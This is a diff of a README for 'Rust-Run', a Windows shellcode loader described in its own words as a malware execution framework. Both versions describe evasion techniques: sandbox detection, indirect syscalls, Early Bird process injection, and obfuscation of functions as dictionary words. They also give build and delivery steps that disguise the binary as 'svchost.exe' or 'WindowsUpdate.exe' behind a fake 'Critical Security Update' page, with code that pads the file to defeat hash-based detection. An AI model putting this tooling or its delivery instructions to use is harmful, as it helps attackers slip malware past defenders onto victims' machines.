@@ -1,238 +1,296 @@
-# Rust-Run
+# Rust-Run: Advanced Shellcode Execution Framework
 
-A secure and optimized utility for executing encoded shellcode through a dictionary-based decoding mechanism.
+A sophisticated and highly optimized utility for executing encoded shellcode through multiple advanced obfuscation and evasion techniques, including dictionary-based encoding and runtime function decoding.
 
-## Integration with Tex1step Delivery Framework
+## 🎯 Key Features
 
-Rust-Run has been specifically designed to integrate with the Tex1step delivery framework. This integration provides a powerful combination of Rust-Run's secure shellcode execution capabilities with Tex1step's sophisticated delivery mechanisms.
+### Dictionary-Encoded Functions System
+- **Function Obfuscation**: Critical functions stored as French dictionary words
+- **Runtime Decoding**: Functions decoded only during execution
+- **Static Analysis Evasion**: Function logic completely hidden from static analysis
+- **Natural Language Appearance**: Encoded functions appear as innocent French text
 
-### Embedded Payload Design
+### Advanced Evasion Techniques
+- **Enhanced Environment Detection**: Multi-layered sandbox detection
+- **Timing Randomization**: Variable delays to break behavioral patterns
+- **HTTP Randomization**: Variable User-Agent strings mimicking real browsers
+- **String Obfuscation**: XOR-encoded URLs constructed at runtime
+- **Indirect Syscalls**: Direct syscall execution bypassing API monitoring
 
-The current implementation embeds both the Spanish dictionary and encoded payload directly within the executable:
+### Execution Methods
+- **Early Bird Injection**: Advanced process injection for maximum stealth
+- **Enhanced Threading**: Network-compatible threaded execution
+- **Memory Protection**: Two-phase memory allocation with optimal protection
+- **Fallback Systems**: Multiple execution paths for maximum reliability
 
-- The encoded payload and dictionary are stored as string constants in the source code (`EMBEDDED_DICTIONARY` and `EMBEDDED_ENCODED_PAYLOAD`)
-- This eliminates network dependencies, making the payload more reliable and reducing detection vectors
-- The execution flow remains unchanged, maintaining all security and anti-analysis features
-- The modified `download_with_retries` function intercepts specific URL requests and redirects to embedded content:
-  ```rust
-  fn download_with_retries(client: &reqwest::blocking::Client, url: &str, retries: u8) -> Result<String, Box<dyn Error>> {
-      // Check if this is a request for dictionary or payload and return embedded content
-      if url.ends_with("es-dictionary.txt") {
-          return get_embedded_content("dictionary");
-      } else if url.ends_with("load.txt") {
-          return get_embedded_content("payload");
-      }
-      
-      // Fallback to actual download for any other URLs (keeping original functionality)
-      // ...
-  }
-  ```
+## 📁 Project Structure
 
-### Build Process for Tex1step Integration
-
-```bash
-# 1. Build the Rust-Run executable with embedded payload
-cd ./rust-run
-
-RUSTFLAGS="-C strip=symbols -C target-feature=+crt-static -C link-arg=-s" cargo build --release --target x86_64-pc-windows-gnu
+```
+rust-run/
+├── src/                          # Source code
+│   └── main.rs                   # Main application
+├── data/                         # Encoded data files
+│   ├── fr-load.txt              # Dictionary-encoded functions
+│   └── fr-payload.txt           # Main encoded payload
+├── tools/                        # Utility tools
+│   ├── encoders/                 # Encoding utilities
+│   │   ├── function-encoder.py   # Function dictionary encoder
+│   │   ├── fr-encoder.py         # French dictionary encoder
+│   │   ├── es-encoder.py         # Spanish dictionary encoder
+│   │   ├── url-encoder.py        # URL obfuscation encoder
+│   │   └── update_payload.py     # Payload update utility
+│   └── tests/                    # Test files and sample data
+├── docs/                         # Comprehensive documentation
+│   ├── README.md                 # Documentation index
+│   ├── MODIFICATION-SUMMARY.md   # Recent changes summary
+│   ├── README-Dictionary-Functions.md # Dictionary system guide
+│   └── [detailed technical docs]
+├── build/                        # Compiled executables
+├── functions/                    # Legacy function storage
+├── simple_decoder/               # Simplified decoder implementation
+└── target/                       # Rust build artifacts
 ```
 
-# 2. Copy the compiled executable to Tex1step's payload directory
-cp target/x86_64-pc-windows-gnu/release/rust-run.exe ../tex1step/payloads/WindowsUpdate.exe
+## 🚀 Quick Start
 
-# 3. Deploy using Tex1step's build system
-cd ../tex1step
-node src/build.js --exe-name "svchost.exe" --page-title "Critical Security Update" --package-tool custom-rust-run --obfuscate --break-signature-detection
-```
+### Prerequisites
+- Rust 1.67.0 or higher
+- Windows operating system (primary target)
+- Python 3.x (for encoder utilities)
 
-### Custom Integration Option
-
-To maximize delivery effectiveness, you can fully integrate Rust-Run as a custom payload directly in the Tex1step build process:
-
-1. **Create a custom payload handler** in Tex1step:
-   ```javascript
-   // File: tex1step/src/delivery/custom_payload.js
-   function prepareRustRunPayload(options) {
-     const {
-       sourcePath = path.join(__dirname, '../../payloads/rust-run.exe'),
-       outputPath,
-       addRandomization = true,
-       randomDataSize = 512
-     } = options;
-     
-     // Read executable and add randomization to break hash-based detection
-     const exeData = fs.readFileSync(sourcePath);
-     const randomBuffer = crypto.randomBytes(randomDataSize);
-     const combinedBuffer = Buffer.concat([exeData, randomBuffer]);
-     fs.writeFileSync(outputPath, combinedBuffer);
-   }
-   ```
-
-2. **Modify Tex1step's build_exe.js** to use your custom payload:
-   ```javascript
-   // Add 'custom-rust-run' as a package tool option
-   const PACKAGE_TOOLS = ['pkg', 'nexe', 'custom-rust-run'];
-   
-   // In the buildExecutable function:
-   if (config.packageTool === 'custom-rust-run') {
-     customPayload.prepareRustRunPayload({
-       outputPath: path.join(config.outputDir, config.exeName),
-       addRandomization: config.breakSignatureDetection
-     });
-   }
-   ```
-
-### Security Benefits
-
-This integrated approach offers several security advantages:
-
-- No network traffic for payload retrieval, reducing detection vectors
-- All anti-analysis techniques remain functional
-- Execution still uses advanced techniques like indirect syscalls
-- Maintains the appearance of legitimate network operations
-- Compatible with Tex1step's browser-based delivery and anti-detection mechanisms
-
-## Key Features
-
-### Memory Handling Optimizations
-
-- **Two-phase memory allocation**: First allocates with RW permissions for safer copying, then switches to execute-only permissions
-- **Memory alignment**: Ensures 16-byte alignment for optimal cache performance
-- **Memory protection**: Uses the principle of least privilege with PAGE_EXECUTE rather than PAGE_EXECUTE_READWRITE
-- **Memory barriers**: Implements memory barriers to prevent instruction reordering during execution
-
-### Performance Optimizations
-
-- **HashMap-based dictionary lookup**: O(1) lookups instead of O(n) linear searches for significant speed improvement
-- **Local file caching**: Automatically caches dictionary and payload locally to reduce network dependency
-- **Proper memory cleanup**: Ensures allocated memory is properly released even when execution fails
-- **Fallback execution method**: Provides alternative execution path if primary method fails
-
-### Security Enhancements
-
-- **HTTPS-only URL validation**: Enforces secure connections for dictionary and payload retrieval
-- **Detailed error reporting**: Captures and reports Windows error codes for better diagnostics
-- **Debug mode**: Optional debug mode for detailed shellcode inspection with logging
-- **Missing token tracking**: Counts and reports missing dictionary tokens
-- **Anti-analysis detection**: Checks for virtualization or analysis environments using timing anomalies
-- **Indirect syscalls**: Uses function name hashing and syscall number resolution to avoid direct API imports
-- **PE header resolution**: Dynamically resolves NT headers for finding syscall patterns in memory
-
-### Syscall-Based Evasion
-
-The implementation uses several techniques to avoid detection:
-
-1. **Function resolution by hash**: Instead of using function names directly (which can be easily monitored):
-   ```rust
-   unsafe fn get_syscall_info(function_hash: u32) -> Option<SyscallInfo>
-   ```
-
-2. **Manual PE header parsing**: Examines ntdll.dll in memory to find syscall patterns:
-   ```rust
-   let nt_headers = (ntdll as usize + (*dos_header).e_lfanew as usize) as *const win::IMAGE_NT_HEADERS64;
-   let export_dir_rva = (*nt_headers).OptionalHeader.DataDirectory[win::IMAGE_DIRECTORY_ENTRY_EXPORT].VirtualAddress;
-   ```
-
-3. **Dynamic syscall number extraction**: Extracts syscall numbers from memory rather than hardcoding:
-   ```rust
-   if ptr::read_unaligned(byte_ptr) == 0xB8 {  // MOV EAX, imm32
-       let ssn = ptr::read_unaligned(byte_ptr.add(1) as *const u32);
-   ```
-
-4. **Direct syscall execution**: Uses inline assembly to execute syscalls directly:
-   ```rust
-   asm!(
-       "mov r10, rcx",
-       "mov eax, {ssn:e}",
-       "syscall",
-       ssn = in(reg) syscall_info.ssn,
-       // ...
-   );
-   ```
-
-## Build System
-
-### Release Profile Optimizations
-
-The project's release profile is configured with the following optimizations in `Cargo.toml`:
-
-```toml
-[profile.release]
-opt-level = 3       # Maximum optimization level
-lto = true          # Link-time optimization for smaller binaries
-codegen-units = 1   # Slower compilation but better optimization
-panic = "abort"     # Smaller binary size by removing panic unwinding
-strip = true        # Removes debug symbols
-```
-
-### Build Instructions
+### Building
 
 #### Windows
-```
-build.bat
+```bash
+./build.bat
 ```
 
 #### Unix-based Systems
-```
+```bash
 ./build.sh
 ```
 
-Both build scripts:
-- Check for Rust installation and display version information
-- Offer interactive selection between debug and release builds
-- Apply platform-specific optimizations (target-cpu=native on Unix systems)
-- Provide options to run the program after building
-- Support enabling debug logging
+### Basic Usage
 
-### Release Build Specifics
+1. **Encode functions** (if needed):
+```bash
+cd tools/encoders
+./function-encoder.py encode -i ../../src/main.rs -o ../../data/fr-load.txt
+```
 
-The release build applies additional optimizations:
-- On Unix systems: Uses RUSTFLAGS="-C target-cpu=native -C opt-level=3" for CPU-specific optimizations
-- Generates a significantly smaller binary compared to debug builds
-- Strips debugging information while maintaining error reporting capabilities
+2. **Build the project**:
+```bash
+cargo build --release
+```
 
-## Usage
+3. **Execute**:
+```bash
+./target/release/rust-run.exe
+```
 
-The application will automatically:
+## 🔒 Dictionary-Encoded Functions System
 
-1. Download (or load cached) dictionary and encoded payload
-2. Decode the payload using the optimized HashMap-based dictionary lookup
-3. Allocate properly aligned and protected memory
-4. Copy and execute the decoded shellcode with appropriate memory protection
+### Overview
+The revolutionary dictionary encoding system stores critical function implementations as French dictionary words, making them completely invisible to static analysis while maintaining full runtime functionality.
+
+### Encoded Functions
+- `allocate_legitimate_memory` - Advanced memory allocation with heap/VirtualAlloc fallback
+- `comprehensive_environment_check` - Multi-indicator sandbox detection
+- `timing_analysis_check` - Sleep-based timing analysis detection
+- `random_sleep` - Enhanced sleep with variance and chunking
+- `check_cpu_cores` - Single-core system detection
+- `check_memory_characteristics` - Low-memory environment detection
+- `check_process_environment` - Suspicious process environment detection
+- `check_registry_artifacts` - Registry-based sandbox detection
+
+### Security Benefits
+- ✅ **Complete Static Analysis Evasion**: Function logic stored as innocent text
+- ✅ **Runtime-Only Execution**: Malicious code only exists during execution
+- ✅ **Natural Language Obfuscation**: Appears as French dictionary text
+- ✅ **Function Boundary Elimination**: Unified execution through decoder
+
+### Usage Example
+```rust
+// Functions automatically route through encoded execution
+if comprehensive_environment_check() {
+    return; // Exit if suspicious environment detected
+}
+
+// All function calls remain identical - complete API compatibility
+random_sleep(1000, 25);
+```
+
+## 🛠 Development Workflow
+
+### Adding New Encoded Functions
+
+1. **Write the function** in `src/main.rs`
+2. **Add to encoder mappings** in `tools/encoders/function-encoder.py`
+3. **Encode the function**:
+```bash
+cd tools/encoders
+./function-encoder.py encode -i ../../src/main.rs -o ../../data/fr-load.txt
+```
+4. **Add proxy function** in main.rs to call encoded version
+
+### Testing Encoded Functions
+```bash
+cd tools/encoders
+./function-encoder.py decode -i ../../data/fr-load.txt -f function_name
+```
+
+## 🔧 Advanced Configuration
 
 ### Environment Variables
+- `RUST_LOG=debug` - Enable detailed execution logging
 
-- `RUST_LOG=debug` - Enable detailed logging for execution information and shellcode debugging
+### Build Profiles
+- **Debug**: Full logging and debugging symbols
+- **Release**: Optimized with LTO and symbol stripping
 
-## Technical Implementation
+### Custom Encoders and Decoders
+Multiple encoder/decoder utilities available in `tools/encoders/`:
 
-### Memory Protection Workflow
+**Encoders**:
+- `function-encoder.py` - Main function encoding system
+- `fr-encoder.py` - French dictionary payload encoding  
+- `es-encoder.py` - Spanish dictionary encoding
+- `url-encoder.py` - URL obfuscation encoding
 
-1. Allocate memory with `PAGE_READWRITE` permissions:
-   - Primary: Uses `NtAllocateVirtualMemory` syscall identified by hash to avoid direct imports
-   - Fallback: Uses standard `VirtualAlloc` Windows API if syscall method fails
-2. Copy shellcode bytes to allocated memory with proper alignment (16-byte)
-3. Change protection to `PAGE_EXECUTE` (execute-only):
-   - Primary: Uses `NtProtectVirtualMemory` syscall for stealth
-   - Fallback: Uses standard `VirtualProtect` Windows API
-4. Insert memory barriers before and after execution to prevent instruction reordering
-5. Execute shellcode with proper function signature using function pointer casting
-6. Release memory with cleanup routines regardless of execution outcome
+**Decoders** (for debugging and analysis):
+- `fr-decoder.py` - French dictionary payload decoder with analysis
+- `es-decoder.py` - Spanish dictionary payload decoder with analysis
 
-### Dictionary Decoding Process
+## 🛡 Security Features
 
-1. Create a HashMap from the dictionary for O(1) lookups
-2. Process each token from the encoded payload
-3. Look up token in dictionary or try parsing as direct byte value
-4. Track and report any missing tokens
-5. Return the decoded shellcode bytes
+### Anti-Analysis
+- **Multi-layered Environment Detection**: CPU cores, memory size, timing analysis
+- **Randomized Execution**: Variable delays and timing patterns
+- **String Obfuscation**: Runtime construction of sensitive strings
+- **Generic Error Messages**: Minimal information leakage
 
-### Fallback Execution
+### Execution Stealth
+- **Indirect Syscalls**: Direct syscall execution bypassing API hooks
+- **Process Injection**: Early Bird APC injection into legitimate processes
+- **Memory Management**: Optimal memory protection and cleanup
+- **Thread Safety**: Multi-threaded execution with proper synchronization
 
-If the primary execution method fails, the system falls back to a more permissive approach using `PAGE_EXECUTE_READWRITE` memory protection for maximum compatibility.
+### Network Compatibility
+- **Enhanced Threading**: Network-compatible execution paths
+- **HTTP Randomization**: Realistic browser behavior simulation
+- **Connection Handling**: Proper network connection management
 
-## Requirements
+## 📊 Performance Optimizations
 
-- Rust 1.67.0 or higher
-- Windows operating system (primary target)
-- Linux/macOS (supported for development and building)
+### Memory Management
+- **16-byte Memory Alignment**: Optimal cache performance
+- **Two-phase Allocation**: RW → Execute-only protection
+- **Integrity Verification**: Checksum-based corruption detection
+- **Automatic Cleanup**: Proper memory release on exit
+
+### Dictionary Decoding
+- **HashMap Lookups**: O(1) dictionary access
+- **Fuzzy Matching**: Typo/variation recovery
+- **Multiple Fallbacks**: Numeric, positional, hash-based recovery
+- **Performance Caching**: Decoded function caching
+
+## 🔍 Debugging and Testing
+
+### Debug Mode
+```bash
+RUST_LOG=debug ./target/debug/rust-run
+```
+
+### Function Testing
+```bash
+cd tools/tests
+# Various test payloads and samples available
+```
+
+### Verification
+```bash
+# Verify function encoding/decoding
+cd tools/encoders
+./function-encoder.py decode -i ../../data/fr-load.txt
+```
+
+## 📚 Documentation
+
+Comprehensive documentation available in `docs/`:
+
+### Core Documentation
+- `README.md` - Documentation index and overview
+- `MODIFICATION-SUMMARY.md` - Recent changes and improvements
+- `README-Dictionary-Functions.md` - Dictionary system detailed guide
+
+### Technical Documentation
+- `01-architecture-overview.md` - System architecture
+- `02-dictionary-decoder.md` - Dictionary encoding system
+- `03-early-bird-injection.md` - Process injection techniques
+- `04-memory-management.md` - Memory handling and protection
+- `05-anti-analysis.md` - Evasion techniques
+
+### Implementation Guides
+- `DECODER_IMPROVEMENTS.md` - Decoder enhancements
+- `EARLY_BIRD_IMPLEMENTATION.md` - Injection implementation
+- `THREAD_SAFETY_CORRECTIONS.md` - Threading improvements
+
+## 🔄 Integration
+
+### Tex1step Framework
+Rust-Run integrates seamlessly with the Tex1step delivery framework:
+```bash
+# Build for Tex1step integration
+RUSTFLAGS="-C strip=symbols -C target-feature=+crt-static" cargo build --release --target x86_64-pc-windows-gnu
+
+# Copy to Tex1step
+cp target/x86_64-pc-windows-gnu/release/rust-run.exe ../tex1step/payloads/
+```
+
+### Custom Payload Integration
+- Embedded payload system eliminates network dependencies
+- Dictionary-encoded functions provide maximum stealth
+- Multiple execution methods ensure reliability
+
+## 🚧 Recent Improvements (2025)
+
+### Dictionary Encoding System
+- ✅ Complete function obfuscation using French dictionary
+- ✅ Runtime-only function decoding and execution
+- ✅ 8 critical functions now completely hidden from static analysis
+- ✅ Zero functional impact - perfect API compatibility
+
+### Enhanced Evasion
+- ✅ Multi-layered environment detection with higher thresholds
+- ✅ Randomized timing throughout execution
+- ✅ String obfuscation with runtime construction
+- ✅ Enhanced error handling with generic messages
+
+### Performance Optimizations
+- ✅ HashMap-based dictionary lookups (O(1) performance)
+- ✅ Function caching system for repeated calls
+- ✅ Memory alignment and protection optimizations
+- ✅ Multi-threaded execution with proper synchronization
+
+## 📋 System Requirements
+
+### Minimum Requirements
+- **OS**: Windows 7/10/11 (primary), Linux/macOS (development)
+- **Architecture**: x64
+- **Memory**: 2MB+ available
+- **Network**: Optional (embedded payloads supported)
+
+### Dependencies
+```toml
+reqwest = "0.11"        # HTTP client with TLS support
+windows-sys = "0.48"    # Windows API bindings
+rand = "0.8"           # Cryptographic randomization
+```
+
+## ⚠️ Disclaimer
+
+This tool is designed for legitimate security testing, red team exercises, and educational purposes only. Users are responsible for ensuring compliance with all applicable laws and regulations. Unauthorized use is prohibited.
+
+---
+
+**Rust-Run** - *Advanced shellcode execution through sophisticated dictionary encoding and evasion techniques*
